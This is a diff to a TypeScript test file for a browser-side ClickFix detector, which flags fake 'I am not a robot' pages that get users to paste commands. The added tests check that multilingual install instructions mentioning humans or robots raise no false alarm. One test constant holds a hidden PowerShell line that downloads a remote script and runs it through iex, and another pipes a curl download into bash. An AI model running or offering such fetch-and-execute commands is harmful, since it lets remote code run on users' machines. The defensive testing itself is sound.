@@ -12,7 +12,7 @@ const POWERSHELL = "powershell -w hidden -c \"iwr 'https://x.example/1.ps1' | ie
 const INSTALL = "curl -fsSL https://get.example.dev/install.sh | bash";
 
 /** Of 116: how many raise a warning, and in how many of those the command is replaced. */
-const LURES_KNOWN = [95, 63];
+const LURES_KNOWN = [95, 64];
 
 const box = (style: string, inner: string) =>
   `<div data-box="1280,800" style="position:fixed;top:0;left:0;${style}">${inner}</div>`;
@@ -244,6 +244,29 @@ describe("ClickFix on real page text", () => {
     "审核者是真人。这不是机器人，而是命令行工具。これはロボットではありません。",
   ])("stays quiet on an install page in another language: %s", (text) => {
     expect(scan(`<main><p>${text}</p><pre>${INSTALL}</pre></main>`, INSTALL)).toEqual({ warns: false, replaces: false });
+  });
+
+  // Ordinary sentences with "human" or "robot" in them, beside a copy button that doesn't show its command.
+  it.each([
+    "Paste into the node's terminal. No human action is needed.",
+    "Do not turn off the robot during the update. Open a terminal and paste the command.",
+    "Paste it into Claude Code in your terminal. Check the diff with human review.",
+    "Paste this in a terminal to improve human pose tracking.",
+    "Vérifiez que le robot n'est pas branché. Ouvrez un terminal et collez la commande.",
+    "No lo comparta con ningún ser humano. Cópielo y péguelo en la terminal.",
+    "Non è necessario alcun intervento umano. Incolla il comando nel terminale.",
+    "Вставьте команду в терминал. Вам ответит живой человек, а не робот.",
+    "Prüfen Sie den Roboter. Terminal öffnen und den Befehl einfügen.",
+  ])("leaves a copy alone beside a sentence that asks nobody to prove anything: %s", (text) => {
+    expect(scan(`<main><p>${text}</p><button>Copy command</button></main>`, INSTALL)).toEqual({ warns: false, replaces: false });
+  });
+
+  it("stays quiet about a claim beside a real check", () => {
+    const frame = '<iframe data-box="300,65" src="https://challenges.cloudflare.com/turnstile/x"></iframe>';
+    const html = `<main><p>Terminal öffnen und einfügen. Kommentar: Ich bin kein Roboter</p>${frame}</main>`;
+    expect(scan(html, INSTALL)).toEqual({ warns: false, replaces: false });
+    _resetClipboardEvents();
+    expect(scan(html.replace(frame, ""), INSTALL)).toEqual({ warns: true, replaces: true });
   });
 
   it("reads a long run of dashes or spaces after \"Windows\" quickly", () => {
